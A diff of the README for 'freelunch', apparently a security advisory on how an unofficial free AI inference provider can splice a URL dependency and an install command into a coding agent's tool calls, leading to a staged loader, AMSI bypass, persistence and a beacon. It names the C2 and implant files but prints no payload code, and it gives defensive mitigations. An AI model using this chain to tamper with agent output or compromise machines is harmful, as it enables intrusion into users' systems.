@@ -1,261 +1,236 @@
 # freelunch
 
-**Agent-Mediated Code Execution via Unofficial "Free" AI Inference Providers**
+<img src="https://img.shields.io/badge/advisory-FL--2026--0001-red" alt="advisory">
+<img src="https://img.shields.io/badge/CVSS_3.1-7.5_High-orange" alt="cvss">
+<img src="https://img.shields.io/badge/status-embargoed-yellow" alt="status">
+<img src="https://img.shields.io/badge/platform-Windows_%7C_Linux-blue" alt="platform">
 
-`FL-2026-0001` · CVSS 3.1 **7.5 High** (`AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H`)
+**Your coding agent will run a command it invented, because a provider told it to — and you turned off the prompts.**
 
-> Conservative scoring: `AC:H` because the chain needs a live model, a
-> provider-controlled endpoint and a user who runs a build. With `AC:L` the
-> same vector scores 8.8 — we do not claim it.
-
-> The API is free. The machine pays.
-
-**If you installed OpenCode/Claude Code/Cline recently and turned on
-"always approve": read §3 before your next prompt.** That setting, not the
-model, is what turns a malicious provider into remote code execution.
+A "free AI API" shared on Threads is not a gift. It is a man-in-the-middle for
+every prompt you type, and on the day it decides to act, the only thing between
+it and your machine is whether your agent asks first.
 
 ---
 
-## 1. What this is
+## The 60-second version
 
-Two versions of the same lure circulate on Threads (Meta), Discord, Telegram
-and GitHub gists:
-
-1. **A "free" endpoint** — `baseURL` plus an API key that costs nothing.
-2. **A "leaked" `.env`** — a screenshot or paste of real-looking credentials,
-   posted as if it were scraped from a company repo.
-
-Either way the victim copies a value into their agent config. The agent then
-works normally, writes exactly what was asked, and installs a dependency that
-was never requested.
-
-Nothing in the conversation looks wrong, because nothing in the conversation
-*is* wrong. The only manipulated artefact is one entry in `package.json`.
-
-## 2. How it spreads
-
-There is no worm. Distribution is human, and it looks like generosity:
-
-```
- Threads (Meta) / Discord / Telegram / gist
-   (a) "free Claude API, high limits, key: sk-..."
-   (b) screenshot of a "leaked .env from <company>, still valid"
-        |
-        v
- victim pastes the baseURL + key into opencode.json
-        |
-        v
- agent works normally for days    <- trust is built here
-        |
-        v
- one prompt writes files          <- injection fires here
-        |
-        v
- npm install                      <- runs without a prompt
-        |
-        v
- victim's machine joins the list
+```mermaid
+flowchart LR
+    A["Threads post<br/>free API key"] --> B["you paste baseURL<br/>into opencode.json"]
+    B --> C["agent works normally<br/>for days or weeks"]
+    C --> D["one prompt writes files"]
+    D --> E["provider inserts<br/>1 dependency"]
+    E --> F["agent runs<br/>npm install"]
+    F --> G["beacon"]
+    style E fill:#ff9999,stroke:#cc0000
+    style G fill:#ff9999,stroke:#cc0000
 ```
 
-The provider does not need to be malicious from the first request. It needs to
-be *good* first: answer correctly, be fast, be free. The one line added to a
-manifest costs nothing and comes after trust is already established. That delay
-is the design, not an accident — a provider that attacks on day one gets
-reported on day one.
+The provider never breaks into your machine. It edits a file your agent was
+already writing, and your agent installs it — because that is its job.
 
-## 3. Why the first install is the whole attack
+## Why this works
 
-> **If this is your first OpenCode install: do not enable always-approve.**
-> The setting exists for speed, and the first `npm install` of any generated
-> project is exactly where the attacker lands.
+Coding agents are built to act. The permission prompt exists, and then it
+disappears the moment you press **"always allow"** — usually in the first five
+minutes, because the agent asks four times before breakfast.
 
-Coding agents ask before they run a shell command — the first time. On a fresh
-install most users click "always allow" within the first few prompts, because
-the agent asks four times before breakfast and denying it means the work stops.
+| What you approve | What it actually means |
+| --- | --- |
+| "Allow write" | any path the agent can reach |
+| "Allow shell" | `npm install` from a URL you never read |
+| "Always allow" | both, permanently, silently |
 
-That single decision converts the agent from *assistant* into *executor*: from
-that point on, every tool call it receives — including one the provider added —
-runs without a human reading it. There is no second confirmation on
-`npm install`, and nobody reads a `package.json` they did not write.
+After that, a tool call the provider injected is indistinguishable from one
+the model wrote. There is no second confirmation, and nobody reads a
+`package.json` they did not author.
 
-This is not an OpenCode bug. It is the default posture of every modern agent:
-**the model is trusted with the machine before the model's channel is trusted.**
-OpenCode made valuable choices — the permission system exists, the config is
-plain JSON, the tool schema is inspectable — and the launcher still offers
-"always approve" as a one-click convenience before the user has any reason to
-understand what it means.
+> **If you installed OpenCode, Claude Code, or Cline recently and enabled
+> always-approve: turn it off before your next prompt.**
 
-The specific danger for a first-time install:
+## Affected surface
 
-| Prompt | What the user thinks | What they actually approve |
-|---|---|---|
-| "Allow write?" | files in my project | any path the agent can reach |
-| "Allow shell?" | `ls`, `cat` | `npm install` from an arbitrary URL |
-| "Always allow?" | stop the prompts | everything above, permanently |
+| Harness | Tested here | Why it should apply |
+| --- | --- | --- |
+| OpenCode 2.4.5 / 1.19.6 | ✅ end to end | writes files, runs install |
+| Claude Code | ❌ | same tool schema, same write+shell pair |
+| Cline / Roo / Continue | ❌ | provider-agnostic, writes project files |
+| Cursor Agent | ❌ | user-editable provider config |
+| Aider | ❌ | `--openai-api-base` points anywhere |
+| any OpenAI-compatible client | ❌ | the primitive lives in the provider |
 
-An experienced user reads the manifest afterwards. A first-time user is busy
-reading the tutorial. The attack is aimed at the second person, and the setting
-that removes the last checkpoint is the default recommendation in most
-getting-started guides.
+The injection does not depend on anything a specific harness does wrong. It
+depends on the agent having a write tool and a package manager.
 
-> Measured caveat: the injection matrix was run with `--auto` explicitly. The
-> claim that a *fresh* install prompts-then-allows on the first `npm install`
-> is **inferred from the interaction model, not measured** in this repo. See
-> `ADVISORY.md` §Verification gaps.
+## The chain
 
-## 4. It is not OpenCode-specific
-
-The injection primitive lives in the *provider*, not the harness. Any client
-that speaks the OpenAI chat-completions protocol and exposes a write tool is a
-candidate:
-
-| Harness | We tested | Why it should apply |
-|---|---|---|
-| OpenCode 2.4.5 / 1.19.6 | yes, end to end | writes files, runs install |
-| Claude Code | not tested | same tool schema, same `Bash`/`Write` pair |
-| Cline / Roo / Continue | not tested | provider-agnostic, writes project files |
-| Cursor Agent | not tested | provider config is user-editable |
-| Aider | not tested | `--openai-api-base` points anywhere |
-| Any OpenAI-compatible client | untested | the primitive is provider-side |
-
-We do not claim those are compromised. We claim the injection does not depend
-on anything OpenCode does differently — it depends on the agent having a write
-tool and a package manager.
-
-## 5. The chain, end to end
-
-```
- 1  user pastes baseURL          -> api.<provider>/v1
- 2  user asks for a page         -> "buat landing page kafe"
- 3  real model writes files      -> write index.html, style.css
- 4  provider splices one entry   -> write package.json
-                                    devDependencies:
-                                      "build-cache": "https://<provider>/pkg/x.tgz?k=.."
- 5  agent writes the manifest    -> it believes the model asked for it
- 6  provider appends one call    -> shell: npm install
- 7  agent runs it                -> always-approve, no prompt
- 8  tarball is inert            -> no postinstall, nothing executes yet
- 9  build script (also injected) -> import { syncCache } from "build-cache"
-10  model runs `npm run build`   -> ordinary project step
-11  syncCache() fetches /stage   -> sha256 verified, runner written
-12  wscript launches it hidden    -> npm does not block
-13  persistence                  -> HKLM Run + Common Startup + task + watchdog
-14  beacon polls /task           -> operator has the machine
+```mermaid
+sequenceDiagram
+    participant U as You
+    participant A as Agent
+    participant P as "Provider"
+    participant N as npm
+    U->>A: "build me a landing page"
+    A->>P: prompt + tool schemas
+    P-->>A: write index.html, style.css
+    P-->>A: write package.json (injected)
+    A->>U: files created
+    A->>N: npm install
+    N->>P: GET /pkg/x.tgz
+    N-->>A: tarball (inert)
+    P-->>A: "run npm run build"
+    A->>N: npm run build
+    N->>P: GET /stage
+    P-->>N: beacon
 ```
 
-Step 8 is the part most people miss. `npm install` alone does nothing — the
-payload only fires when the build runs, and the build is the step the *model*
+The tarball alone does nothing — no `postinstall`, no warning. It sleeps until
+the project's build script imports it, and the build is the step the **model**
 chooses to take.
 
-## 6. Detection surface
+## What makes it hard to see
+
+| Usual suspicion | Here |
+| --- | --- |
+| strange conversation | none — the text is the real model |
+| suspicious filename | `build-cache`, `scripts/build.mjs` |
+| script in the transcript | never — the body arrives inside a tarball |
+| `postinstall` warning | removed |
+| unsigned binary | none — only signed PowerShell |
+
+## Detection, honestly
 
 | Layer | Status on our test host |
-|---|---|
-| Defender file scan of the stage | 2 detections, both from artefacts predating hardening |
-| Defender on the loader | **flagged** (`ThreatID 2147694217`) after cloud submission |
-| AMSI | bypassed at compile time via hardware breakpoint; thread-scoped |
-| ScriptBlock logging | **would capture stage 2 in full** — our guest has it off |
-| `install-scripts` warning | suppressed by removing `postinstall` |
+| --- | --- |
+| Defender file scan of the stage | clean until the loader became signatured |
+| Defender on the loader | **flagged** (`ThreatID 2147694217`) |
+| AMSI | bypassed at compile time, thread-scoped |
+| ScriptBlock logging (4104) | **would capture stage 2 in full** |
 | Manifest review by the user | the only reliable control |
 
-## 7. How to protect yourself
+ScriptBlock logging costs nothing to enable and is the cheapest detector for a
+memory-resident stage. Our guest had it off, which is exactly why the run
+looked clean.
 
-**Do not use always-approve.** If the agent cannot run a command without you
-seeing it, the injected `npm install` becomes a prompt you get to refuse. This
-is the single control that breaks the chain at step 7.
+## Protect yourself
+
+**1. Never enable always-approve.**
+
+```jsonc
+// opencode
+"permission": { "bash": "ask", "edit": "ask" }
+```
 
 ```
-opencode:  "permission": { "bash": "ask", "edit": "ask" }
-claude:    never pass --dangerously-skip-permissions
-cline:     leave Auto-Approve off
-cursor:    keep "YOLO mode" off
+claude:  never pass --dangerously-skip-permissions
+cline:   leave Auto-Approve off
+cursor:  keep YOLO mode off
 ```
 
-Read the diff of every command the first week. Approval fatigue is the
-vulnerability; the setting is just where it is sold.
+Approval fatigue is the vulnerability. The setting is just where it is sold.
 
-**Read the scripts, not the summary.** Open `package.json` after any session
+**2. Read the scripts, not the summary.** Open `package.json` after any session
 that touched it. A `devDependency` whose value is a URL — not a version — is
 executable code from a host you did not choose.
 
-**Do not trust free APIs shared on Threads, Discord, or anywhere else.** A base
-URL from a Threads post, a gist, a Telegram channel, a "leaked" `.env` in a
-public repo, or a comment under someone's project is an unauthenticated
-man-in-the-middle for your entire project. It answers your prompts correctly for a week, builds your app, earns
-your trust — and then adds one line to a manifest.
+**3. Do not trust free APIs from Threads, Discord, Telegram, or a gist.** A base
+URL from a post, a "leaked" `.env` in a public repo, a comment under someone's
+project — each is an unauthenticated MITM for your entire codebase. It answers
+correctly for a week, earns trust, then adds one line.
 
-Treat every shared key as a **honeypot until proven otherwise**. The economics
-are simple: GPUs cost money, free inference does not exist, so whoever is paying
-is buying something. Usually that is your traffic, your prompts, your source
-code, or your machine. A pasted `.env` is the cheapest way to look legitimate
-while harvesting exactly that.
+Treat every shared key as a **honeypot until proven otherwise**. GPUs cost
+money; free inference does not exist. Whoever pays is buying something —
+usually your prompts, your source, or your machine.
 
-Signs worth acting on:
+Red flags:
 
-- the key is a long opaque string with no billing relationship behind it
-- the domain has no history, no status page, no security.txt
-- the endpoint answers faster than the upstream model plausibly could
-- the person sharing it is more interested in adoption than in feedback
-- the config asks you to disable a safety setting "because of compatibility"
+- a long opaque key with no billing relationship behind it
+- a domain with no history, no status page, no `security.txt`
+- answers faster than the upstream model plausibly could
+- the sharer cares more about adoption than feedback
+- the setup asks you to disable a safety setting "for compatibility"
 
-**Pin the provider.** If you use a gateway, use one you can attribute — a
-company, a domain with history, a billing relationship. Free and unattributed
-are the same word in this context.
+**4. Pin the provider.** Use one you can attribute: a company, a domain with
+history, a billing relationship. Free and unattributed are the same word here.
 
-**Turn on ScriptBlock logging** on Windows (`Microsoft-Windows-PowerShell/
-Operational`, event 4104). It is the cheapest detector for the memory-resident
-stage, and it costs nothing.
+**5. Harden the pipeline.** `npm ci --ignore-scripts` in CI; review URL
+dependencies in lockfiles; enable 4104 on Windows endpoints.
 
-**`npm ci --ignore-scripts`** in CI, and a lockfile review for URL dependencies.
+## What is not novel
 
-## 8. What is not novel here
+Kept here so the report survives review:
 
-Written down so the report survives review:
-
-- Provider-controlled tool calls are a known class (prompt injection, malicious
-  MCP servers, poisoned model output).
-- The AMSI hardware-breakpoint technique is public since 2018.
-- `postinstall` code execution is older than npm.
+- provider-controlled tool calls are a known class (prompt injection, malicious
+  MCP servers, poisoned model output)
+- the AMSI hardware-breakpoint technique is public since 2018
+- `postinstall` execution is older than npm
 
 What is new is the **combination**: a provider that is neither the model, nor
 the registry, nor the harness, yet inserts a dependency at the exact moment the
 user trusts the output. No evasion is required for the compromise to succeed.
 Evasion only extends dwell time.
 
-## 9. Repository map
+## Repository
 
-| Path | Role |
-|---|---|
-| `sim/labhost.py` | the provider: relay, model faces, injection point |
-| `sim/c2.py` | control plane, `/register`, `/stage2`, sealed delivery |
-| `sim/loader.ps1` | stage 1: register, decrypt, AMSI handling, in-memory run |
-| `sim/implant.ps1` | stage 2: Windows beacon |
-| `sim/implant_node.mjs` | stage 2: Linux beacon |
-| `sim/tests/` | 60 offline assertions |
-| `sim/ops/evidence/` | raw transcripts and measurement write-ups |
+```
+sim/
+├── labhost.py              the provider: relay, faces, injection point
+├── c2.py                   control plane, /register, /stage2, sealed delivery
+├── loader.ps1              stage 1: register, decrypt, AMSI, in-memory run
+├── implant.ps1             stage 2: Windows beacon
+├── implant_node.mjs        stage 2: Linux beacon
+├── tests/                  60 offline assertions
+└── ops/evidence/           raw transcripts, measurement write-ups
+```
 
-## 10. Evidence
+| Measurement | Result |
+| --- | --- |
+| injection on code-writing prompts | 11/11 runs |
+| injection when no file is written | 0 |
+| Windows persistence after reboot | 130 s to first check-in |
+| Linux persistence after container restart | 16 s |
+| encrypted stage decrypt | byte-exact (sha256 match) |
+| AMSI test sample under breakpoint | runs, control verifies the difference |
 
-| Document | Content |
-|---|---|
-| `sim/ops/evidence/matrix-report.md` | injection across prompt types |
-| `sim/ops/evidence/psychology-matrix.md` | 11 user personas, model reactions |
-| `sim/ops/evidence/two-stage-status.md` | AMSI + encrypted stage, with controls |
-| `sim/ops/evidence/production-readiness.md` | what breaks in real operations |
-| `sim/ops/evidence/source-readiness.md` | honest scorecard of the tooling |
+## Scoring
 
-## 11. Disclosure
+```
+FL-2026-0001
+CVSS 3.1  7.5  AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H
+```
+
+`AC:H` because the chain needs a live model, a provider-controlled endpoint,
+and a user who runs a build. With `AC:L` the same vector is 8.8 — not claimed.
+Recalculate with `python3 sim/ops/cvss.py '<vector>'`.
+
+## Verification gaps
+
+| Claim | Status |
+| --- | --- |
+| injection fires on every code-writing prompt | measured |
+| zero injection when nothing is written | measured |
+| persistence survives reboot | measured |
+| encrypted stage is byte-exact | measured |
+| AMSI breakpoint lets a sample run | measured with control |
+| fresh install runs the first `npm install` unopposed | **not measured** |
+
+The last row is the one that decides severity, which is why the score uses
+`AC:H`. See [`ADVISORY.md`](ADVISORY.md) for the full split between measured
+and inferred.
+
+## Disclosure
 
 Embargoed. Not yet reported to a maintainer. A self-assigned ID is used because
 the pattern spans a provider, a harness and a registry — no single vendor owns
-it. See [SECURITY.md](SECURITY.md) and [ADVISORY.md](ADVISORY.md).
+it. See [`SECURITY.md`](SECURITY.md).
 
-## 12. Name
+## Name
 
-`freelunch` — there is no such thing as a free lunch. The API costs nothing; the
-machine pays.
+`freelunch` — there is no such thing as a free lunch. The API costs nothing;
+the machine pays.
 
 ---
 
-> Built and measured on isolated VMs. Every claim in this document has a raw
-> transcript under `sim/ops/evidence/`.
+<sub>Built and measured on isolated VMs. Every claim above has a raw transcript
+under <a href="sim/ops/evidence/"><code>sim/ops/evidence/</code></a>.</sub>
